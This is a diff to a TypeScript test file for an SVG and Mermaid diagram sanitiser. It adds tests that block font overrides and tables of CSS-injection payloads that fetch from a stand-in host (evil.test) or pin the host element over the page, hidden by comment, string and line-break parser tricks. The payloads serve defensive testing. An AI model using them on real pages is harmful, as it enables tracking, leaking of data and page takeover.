@@ -6,6 +6,7 @@ import {
 	cleanSvgElement,
 	inertCss,
 	MERMAID,
+	mermaidConfig,
 	mountSvg,
 	nodeIdOf,
 } from "../src/review/diagram.tsx";
@@ -116,7 +117,6 @@ describe("a drawn diagram on the page", () => {
 					'@import "https://evil.test/b.css";',
 					"@font-face { font-family: x; src: url(https://evil.test/f.woff) }",
 					'.n { fill: url("https://evil.test/p.png"); background: image-set("https://evil.test/i.png" 1x) }',
-					".e { fill: u\\rl(https://evil.test/e.png) }",
 					".m { marker-end: url(#arrow) }",
 					"</style>",
 					'<rect style="fill: url(https://evil.test/s.png)" fill="url(https://evil.test/f.png)" filter="url(#shadow)"/>',
@@ -146,7 +146,7 @@ describe("a drawn diagram on the page", () => {
 describe("a Mermaid source", () => {
 	it("lets no %%{init}%% change the theme's CSS, any font or font size, colours or labels", async () => {
 		const { default: mermaid } = await import("mermaid");
-		mermaid.initialize(MERMAID);
+		mermaid.initialize(mermaidConfig(mermaid.mermaidAPI.defaultConfig));
 		await mermaid.parse(
 			[
 				'%%{init: {"themeCSS": "body { display: none }", "fontSize": 9, "fontFamily": "x",',
@@ -173,6 +173,44 @@ describe("a Mermaid source", () => {
 		expect(config.sequence?.messageFontFamily).not.toBe("Comic Sans MS");
 		expect(config.c4?.personFontSize).not.toBe(9);
 	});
+
+	it.each([
+		[
+			"directive",
+			'%%{init: {"quadrantChart": {"xAxisLabelFontSize": 9, "yAxisLabelFontSize": 9, "pointLabelFontSize": 9}}}%%',
+		],
+		[
+			"front matter",
+			[
+				"---",
+				"config:",
+				"  quadrantChart:",
+				"    xAxisLabelFontSize: 9",
+				"    yAxisLabelFontSize: 9",
+				"    pointLabelFontSize: 9",
+				"---",
+			].join("\n"),
+		],
+	])(
+		"lets no %s shrink a quadrant chart's labels, as Mermaid names every font and size",
+		async (_way, setting) => {
+			const { default: mermaid } = await import("mermaid");
+			mermaid.initialize(mermaidConfig(mermaid.mermaidAPI.defaultConfig));
+			await mermaid.parse(
+				[
+					setting,
+					"quadrantChart",
+					"  x-axis Low --> High",
+					"  y-axis Low --> High",
+					"  A: [0.3, 0.6]",
+				].join("\n"),
+			);
+			const quadrant = mermaid.mermaidAPI.getConfig().quadrantChart;
+			expect(quadrant?.xAxisLabelFontSize).not.toBe(9);
+			expect(quadrant?.yAxisLabelFontSize).not.toBe(9);
+			expect(quadrant?.pointLabelFontSize).not.toBe(9);
+		},
+	);
 });
 
 /**
@@ -198,6 +236,44 @@ const HIDDEN_FETCHES = {
 		'<style>svg { background: \\69mage-set("https://evil.test/j.png" 1x) }</style>',
 } as const;
 
+/**
+ * The re-review's payloads: CSS the old cleaning read differently from Chrome, where a comment hid in
+ * a `url(#…)`, a string, a CR or an escaped line break, and what followed fetched or moved the host.
+ */
+const UNREADABLE = {
+	"a comment opened in a url(#…)":
+		"<style>.a{fill:url(#/*)}svg{background:url(https://evil.test/1.png)}.b{x:1/**/}</style>",
+	"the same in a style attribute":
+		'<rect style="fill:url(#/*);mask-image:url(https://evil.test/2.png);x:/**/"/>',
+	"an image-set behind one":
+		'<style>.a{fill:url(#/*)}svg{background:image-set("https://evil.test/3.png" 1x)}.b{x:1/**/}</style>',
+	"an @import behind one": '<style>@x url(#/*);@import "https://evil.test/4.css";@y{/**/}</style>',
+	"an attribute selector behind one":
+		'<style>.a{fill:url(#/*)}rect[width^="1"]{mask-image:url(https://evil.test/5.png)}.b{x:1/**/}</style>',
+	"the page's mode read through :host-context":
+		'<style>.a{fill:url(#/*)}:host-context(html[data-mode="dark"]) svg{background:url(https://evil.test/6.png)}.b{x:1/**/}</style>',
+	"a quote the browser reads as a bad URL":
+		'<style>.a{fill:url(#")}.b{x:"/*"}svg{background:url(https://evil.test/7.png)}.c{x:"*/"}</style>',
+	"a CR that ends a string":
+		'<style>.a{x:"&#13;"/*"}svg{background:url(https://evil.test/8.png)}.b{x:"*/"}</style>',
+	"an escaped CR LF that continues one":
+		'<style>.a{x:"\\&#13;\n/*"}svg{background:url(https://evil.test/9.png)}.b{x:"*/"}</style>',
+	"a fixed host behind a comment":
+		"<style>.a{fill:url(#/*)}:host{position:fixed!important;inset:0!important}.b{x:1/**/}</style>",
+	"a host named through a comment":
+		"<style>:/**/host{position:fixed!important;inset:0!important}:/**/HOST{inset:0}:/**/host-context(body){inset:0}</style>",
+	"a same-origin path behind a fragment":
+		"<style>svg{background:url(/*/../evil-probe?q=*/#x)}</style>",
+} as const;
+
+/** CSS functions that fetch, which Chrome doesn't support yet. */
+const LATENT = {
+	"src()": '<style>svg{background:src("https://evil.test/a.png")}</style>',
+	"image()": '<style>svg{background:image("https://evil.test/b.png")}</style>',
+	"cross-fade()":
+		'<style>svg{background:cross-fade("https://evil.test/c.png", "https://evil.test/d.png")}</style>',
+} as const;
+
 describe("a drawn diagram's CSS", () => {
 	// What is left is what the CSS parser reads: nothing that fetches, and no escape that could
 	// decode into it. (A piece like `@imp ort "https://…"` may stay, as inert as any unknown rule.)
@@ -205,11 +281,24 @@ describe("a drawn diagram's CSS", () => {
 		expect(cleanSvg(svgOf(markup))).not.toMatch(/url\(|@import|@font-face|image-set\(|\\/i),
 	);
 
-	it("leaves CSS that fetches nothing exactly as written, escapes and all", () => {
+	it("leaves CSS that fetches nothing and hides nothing exactly as written", () => {
 		const css =
-			'.label { font-family: "a\\62 c"; } .m { marker-end: url(#arrow) } .n { fill: url("#g") }';
+			'.label { font-family: "system-ui"; } .m { marker-end: url(#arrow) } .n { fill: url("#g") }';
 		expect(inertCss(css)).toBe(css);
 	});
+
+	it.each(Object.entries(UNREADABLE))(
+		"refuses CSS it can't read as the browser does: %s",
+		(_kind, markup) => {
+			const out = cleanSvg(svgOf(markup));
+			expect(out).not.toMatch(/evil|:host|@import|image-set|cross-fade|\/\*|\\/i);
+		},
+	);
+
+	it.each(Object.entries(LATENT))(
+		"keeps out %s, which Chrome will fetch once it ships it",
+		(_kind, markup) => expect(cleanSvg(svgOf(markup))).not.toMatch(/evil/),
+	);
 
 	it("keeps a diagram's rules off the element it is drawn in", () => {
 		const out = cleanSvg(
